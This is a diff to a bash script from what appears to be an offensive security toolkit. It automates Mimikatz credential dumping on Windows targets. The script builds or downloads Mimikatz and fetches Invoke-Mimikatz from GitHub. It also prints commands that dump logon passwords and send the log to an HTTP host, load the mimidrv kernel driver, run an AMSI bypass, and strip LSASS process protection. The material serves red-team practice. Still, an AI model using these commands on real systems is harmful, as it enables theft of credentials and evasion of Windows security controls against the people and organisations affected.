@@ -151,19 +151,29 @@ write_ntlm_hash_to_file() {
 
 download_mimikatz() {    
     if [[ ! -z $compile_mimikatz ]] && [[ $compile_mimikatz == "false" ]]; then
-        cp /usr/share/windows-resources/mimikatz/x64/mimikatz.exe .
-        cp /usr/share/windows-resources/mimikatz/x64/mimidrv.sys .
+        if [[ -z $target_architecture ]] || [[ $target_architecture == "x64" ]]; then
+            cp /usr/share/windows-resources/mimikatz/x64/mimikatz.exe .
+            cp /usr/share/windows-resources/mimikatz/x64/mimidrv.sys .
+        else
+            cp /usr/share/windows-resources/mimikatz/Win32/mimikatz.exe .
+            cp /usr/share/windows-resources/mimikatz/Win32/mimidrv.sys .
+        fi
     else
         build_mimikatz
         cp "$target_build_dir/mimikatz.exe" .
-        cp /usr/share/windows-resources/mimikatz/x64/mimidrv.sys .
+        if [[ -z $target_architecture ]] || [[ $target_architecture == "x64" ]]; then
+            cp /usr/share/windows-resources/mimikatz/x64/mimidrv.sys .
+        else
+            cp /usr/share/windows-resources/mimikatz/Win32/mimidrv.sys .
+        fi
     fi
     generate_windows_download "mimikatz.exe"
     generate_windows_download "mimidrv.sys"
 }
 
 download_invoke_mimikatz() {
-    cp /usr/share/windows-resources/powersploit/Exfiltration/Invoke-Mimikatz.ps1 .
+    local url="https://raw.githubusercontent.com/mattifestation/PowerSploit/master/Exfiltration/Invoke-Mimikatz.ps1"
+    wget "$url" -O "Invoke-Mimikatz.ps1"
     generate_iwr_cradle "Invoke-Mimikatz.ps1" 
 }
 
@@ -208,25 +218,41 @@ run_mimikatz_logonpasswords() {
     prepare_mimikatz
     echo ".\\$mimikatz_exe_filename \"$mimikatz_privilege_debug\" \"$mimikatz_mimidrv\" \"$mimikatz_processprotect\" \"$mimikatz_logonpasswords\" exit > $mimikatz_log"
     echo ".\\$mimikatz_exe_filename \"$mimikatz_privilege_debug\" \"$mimikatz_logonpasswords\" exit > $mimikatz_log"
-    echo 'iwr -Uri http://'$http_ip':'$http_port'/'"$mimikatz_log"' -Infile '"$mimikatz_log"' -Method Put;'
+    upload_file "$mimikatz_log"
 }
 
 build_mimikatz() {
     local url="https://github.com/gentilkiwi/mimikatz/archive/refs/heads/master.zip"
     download_git_masterzip "$url" "mimikatz"
-    msbuild_platform="x64"
+    if [[ -z $target_architecture ]] || [[ $target_architecture == "x64" ]]; then
+        msbuild_platform="x64"
+    else
+        msbuild_platform="Win32"
+    fi
+    if cat mimikatz/mimilove/mimilove.c | grep -q "#pragma warning(suppress : 4996)"; then
+        echo "Warning suppression already present"
+    else
+        sed -i 's/^\([[:space:]]*\)\(.*GetVersionEx.*\)/\1#pragma warning(suppress : 4996)\n\1\2/' mimikatz/mimilove/mimilove.c
+    fi
+    local target_architecture_original="$target_architecture"
+    target_architecture=
     msbuild_additional_options="\"/p:VCTargetsPath=C:\\Program Files\\Microsoft Visual Studio\\2022\\Community\\MSBuild\\Microsoft\\VC\\v170\\\\\" "
     msbuild_additional_options+="\"/p:CurrentVCTargetsPath=C:\\Program Files\\Microsoft Visual Studio\\2022\\Community\\MSBuild\\Microsoft\\VC\\v170\\\\\" "
+    msbuild_additional_options+="/p:SDLCheck=false /p:TreatWarningAsError=false "    
     msbuild_use_nuget_restore="false"
     build_windows_msbuild "mimikatz"
     unzip -o "$target_build_dir.zip"
     generate_windows_download "$target_build_dir/mimikatz.exe" "mimikatz.exe"
+    target_architecture="$target_architecture_original"
 
 }
 
 prepare_mimikatz() {
     if [[ -z $mimikatz_log ]]; then
-        mimikatz_log="mimikatz.log"
+        if [[ -z $target_ip ]]; then
+            target_ip="$ip"
+        fi
+        mimikatz_log="mimikatz_$target_ip.log"
     fi
     if [[ -z $mimikatz_exe_filename ]]; then
         mimikatz_exe_filename="mimikatz.exe"
@@ -441,4 +467,20 @@ run_pypykatz_lsadump() {
     else
         jq -r '."'"$lsass_dump"'".logon_sessions[].msv_creds[0] | select (.username != null ) |  {username: .username, ntlm: .NThash}' "$lsass_json"
     fi
+}
+
+get_lsass_protected() {
+    echo "Get-ItemProperty -Path \"HKLM:\SYSTEM\CurrentControlSet\Control\Lsa\" -Name \"RunAsPPL\", \"RunAsPPLBoot\" -ErrorAction SilentlyContinue"
+}
+
+run_mimikatz_remove_ppl() {
+
+    download_mimikatz
+    generate_windows_download  mimidrv.sys
+    echo "sc.exe create mimidrv binPath= $temp_dir\\mimidrv.sys type= kernel start= demand"
+    echo "sc.exe start mimidrv"
+    get_amsi_bypass
+    download_invoke_mimikatz
+    echo "Invoke-Mimikatz -Command \"\`\"!processprotect /process:lsass.exe /remove\`\"\""
+
 }
